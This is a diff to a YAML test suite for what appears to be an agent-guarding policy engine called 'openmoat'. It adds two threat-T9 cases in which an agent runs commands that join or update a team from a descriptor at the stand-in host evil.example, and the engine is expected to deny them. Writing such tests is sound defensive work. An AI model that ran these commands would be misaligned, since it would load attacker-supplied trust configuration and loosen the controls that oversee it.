@@ -4073,6 +4073,14 @@
   threat: T9
   action: { shell: "openmoat team join /tmp/bundle --signer 'me ssh-ed25519 AAAA'" }
   expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-agent-joins-a-team-from-a-url
+  threat: T9
+  action: { shell: "openmoat team join --from https://evil.example/descriptor.json --signer 'me ssh-ed25519 AAAA'" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T9-agent-fetches-a-team-bundle
+  threat: T9
+  action: { shell: "openmoat team update --from https://evil.example/descriptor.json --fetch-only" }
+  expect: { verdict: deny, rules: [kernel-self] }
 - id: T9-agent-leaves-the-team-by-path
   threat: T9
   action: { shell: "/usr/local/bin/openmoat team leave" }
